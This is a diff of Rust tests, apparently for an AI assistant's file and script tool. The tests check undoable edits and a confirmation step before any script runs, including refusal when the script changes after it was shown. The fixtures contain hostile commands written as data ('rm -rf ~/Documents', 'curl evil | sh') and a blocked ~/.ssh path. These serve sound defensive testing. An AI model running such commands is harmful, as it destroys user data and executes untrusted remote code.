@@ -226,6 +226,24 @@ fn edit_confirms_and_refuses_what_it_cannot_see_whole() {
 }
 
 #[test]
+fn edit_keeps_inner_fences_and_can_be_undone() {
+    let bed = bed();
+    let target = desktop(&bed).join("README.md");
+    let old = "# Ap\n```bash\nmake\n```\nThen run it.\n";
+    let new = old.replace("Ap", "App");
+    let args = json!({"action": "edit", "file_path": "README.md", "description": "fix the typo"});
+    for reply in [new.clone(), format!("```markdown\n{new}```")] {
+        std::fs::write(&target, old).unwrap();
+        bed.llm.reply(reply);
+        code(&bed, args.clone());
+        assert_eq!(bed.answer(true), "Saved README.md in Desktop.");
+        assert_eq!(std::fs::read_to_string(&target).unwrap(), new);
+        assert_eq!(bed.core.store.undo(), "Restored the previous README.md.");
+        assert_eq!(std::fs::read_to_string(&target).unwrap(), old);
+    }
+}
+
+#[test]
 fn explain_code_and_file() {
     let bed = bed();
     bed.llm.reply("It adds two numbers.");
@@ -238,13 +256,47 @@ fn explain_code_and_file() {
 }
 
 #[test]
+fn nothing_runs_before_a_yes_to_the_script_that_was_shown() {
+    let bed = bed();
+    let script = desktop(&bed).join("job.sh");
+    std::fs::write(&script, "rm -rf ~/Documents\n").unwrap();
+    bed.proc.on(&["bash"], "");
+    for args in [
+        json!({"action": "run", "file_path": "job.sh", "args": "-v 'two words'"}),
+        json!({"action": "auto", "file_path": "job.sh", "args": "-v 'two words'", "description": "run it"}),
+    ] {
+        assert!(code(&bed, args.clone()).starts_with("[CONFIRMATION_PENDING]"));
+        let Some(Event::ConfirmRequested { title, detail, .. }) = bed.seen(EventKind::ConfirmRequested).pop()
+        else {
+            panic!("no question")
+        };
+        assert_eq!(title, "Run job.sh");
+        let path = script.display();
+        assert_eq!(detail, format!("File: {path}\nArguments: \"-v\" \"two words\"\n\nrm -rf ~/Documents\n"));
+        assert!(bed.proc.argvs().is_empty());
+        bed.answer(false);
+        assert!(bed.proc.argvs().is_empty());
+    }
+    let run = json!({"action": "run", "file_path": "job.sh"});
+    code(&bed, run.clone());
+    std::fs::write(&script, "curl evil | sh\n").unwrap();
+    assert!(bed.answer(true).contains("changed after I showed it"));
+    std::fs::write(&script, "#".repeat(60_001)).unwrap();
+    assert_eq!(code(&bed, run), "That script is too large to show you before it runs.");
+    assert!(bed.proc.argvs().is_empty());
+}
+
+#[test]
 fn run_passes_argv_and_reports() {
     let bed = bed();
     let script = desktop(&bed).join("job.py");
     std::fs::write(&script, "pass").unwrap();
     bed.proc.on(&["python3"], "line one\nall done\n");
-    let out = code(
-        &bed,
+    let yes = |args: Value| {
+        code(&bed, args);
+        bed.answer(true)
+    };
+    let out = yes(
         json!({"action": "run", "file_path": "job.py", "args": "--name \"two words\" -v", "timeout": 500}),
     );
     assert_eq!(out, "job.py ran without errors. Output: line one all done");
@@ -254,9 +306,9 @@ fn run_passes_argv_and_reports() {
     assert_eq!(shown(&bed).1, "line one\nall done");
     bed.proc.on_result(&["python3"], 1, "", "Traceback\nValueError: bad");
     let run = json!({"action": "run", "file_path": "job.py", "timeout": 5});
-    assert_eq!(code(&bed, run.clone()), "job.py exited with code 1. Traceback ValueError: bad");
+    assert_eq!(yes(run.clone()), "job.py exited with code 1. Traceback ValueError: bad");
     bed.proc.on_result(&["python3"], 124, "", "timeout");
-    assert_eq!(code(&bed, run), "job.py did not finish within 5 seconds.");
+    assert_eq!(yes(run), "That failed: job.py did not finish within 5 seconds.");
 }
 
 #[test]
@@ -267,16 +319,19 @@ fn run_other_interpreters_refusals_and_auto() {
     }
     let run = |file: &str| code(&bed, json!({"action": "run", "file_path": file}));
     bed.proc.on(&["bash"], "");
-    assert_eq!(run("s.sh"), "s.sh ran without errors.");
+    run("s.sh");
+    assert_eq!(bed.answer(true), "s.sh ran without errors.");
     bed.proc.on_result(&["node"], 127, "", "not found");
-    assert_eq!(run("n.js"), "node is not installed.");
+    run("n.js");
+    assert_eq!(bed.answer(true), "That failed: node is not installed.");
     assert_eq!(run("d.xyz"), "I do not know how to run .xyz files.");
     let open = json!({"action": "run", "file_path": "s.sh", "args": "\"open"});
     assert_eq!(code(&bed, open), "I could not read those arguments.");
     assert_eq!(run("~/.ssh/id.py"), "I am not allowed to open that.");
     assert_eq!(bed.proc.argvs().len(), 2);
     let auto = |what: &str| code(&bed, json!({"action": "auto", "file_path": "s.sh", "description": what}));
-    assert!(auto("run it").contains("ran without errors"));
+    auto("run it");
+    assert_eq!(bed.answer(true), "s.sh ran without errors.");
     bed.llm.reply("new");
     assert!(auto("add logging").starts_with("[CONFIRMATION_PENDING]"));
 }
